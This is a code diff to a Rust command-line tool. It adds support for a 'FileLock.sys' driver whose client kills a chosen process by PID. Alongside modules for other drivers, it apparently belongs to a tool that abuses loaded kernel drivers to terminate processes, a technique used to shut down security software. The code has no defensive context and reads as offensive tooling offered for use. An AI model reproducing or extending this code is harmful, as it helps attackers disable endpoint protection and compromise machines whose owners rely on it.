@@ -3,9 +3,11 @@ mod minifilter;
 mod usafe;
 mod utils;
 mod monprocessex;
+mod filelock;
 
 use crate::usafe::UsafeClient;
 use std::env;
+use crate::filelock::FileLockClient;
 use crate::monprocessex::MonProcessEX;
 
 fn main() {
@@ -119,6 +121,24 @@ fn main() {
             }
         }
         
+    }
+    else if driver_file_name.eq_ignore_ascii_case("FileLock.sys") {
+        let client = match FileLockClient::new(&service_name, &driver_path) {
+            Ok(c) => c,
+            Err(e) => {
+                println!("[!] Failed to initialize FileLockClient: {}", e);
+                return;
+            }
+        };
+        
+        match client.kill_process(target_pid) {
+            Ok(_) => {
+                println!("[+] Successfully requested termination of PID {}", target_pid);
+            }
+            Err(e) => {
+                println!("[!] Failed to kill process {}: {}", target_pid, e);
+            }
+        }
     }
     else {
         println!("[!] Unsupported driver: {}, only usafe.sys is supported", driver_file_name);
